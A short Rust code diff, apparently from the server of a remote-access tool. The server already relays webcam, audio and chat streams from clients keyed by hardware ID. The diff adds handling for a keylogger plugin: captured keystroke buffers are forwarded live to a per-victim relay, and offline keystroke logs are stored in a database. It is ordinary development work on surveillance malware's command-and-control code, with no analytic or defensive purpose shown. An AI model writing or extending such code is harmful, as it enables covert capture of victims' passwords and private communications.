@@ -310,6 +310,7 @@ pub async fn handle_client(connection: quinn::Connection, state: AppState) -> Re
                         let audio_relays = audio_relays.clone();
                         let webcam_relays = webcam_relays.clone();
                         let chat_relays = chat_relays.clone();
+                        let keylogger_relays = state.keylogger_relays.clone();
                         let connection = connection.clone();
                         tokio::spawn(async move {
                             // Read ALL frames from this stream (supports persistent streams
@@ -448,6 +449,22 @@ pub async fn handle_client(connection: quinn::Connection, state: AppState) -> Re
                                                     });
                                                 }
                                                 continue; // Don't store webcam frames in DB
+                                            }
+                                        }
+                                    } else if response.origin_plugin_id == 8 {
+                                        if let Some(ref payload) = response.data {
+                                            if let Ok(keylogger_resp) = bincode::deserialize::<shared::models::keylogger::KeyloggerResponse>(payload) {
+                                                match keylogger_resp {
+                                                    shared::models::keylogger::KeyloggerResponse::Keystrokes { buffer } => {
+                                                        if let Some(tx) = keylogger_relays.get(&hwid_clone) {
+                                                            let _ = tx.send(buffer);
+                                                        }
+                                                        continue; // Don't store live keystrokes in DB
+                                                    }
+                                                    _ => {
+                                                        // Other responses like OfflineLogsFetched will fall through and be saved to the DB
+                                                    }
+                                                }
                                             }
                                         }
                                     } else if response.origin_plugin_id == 11 {
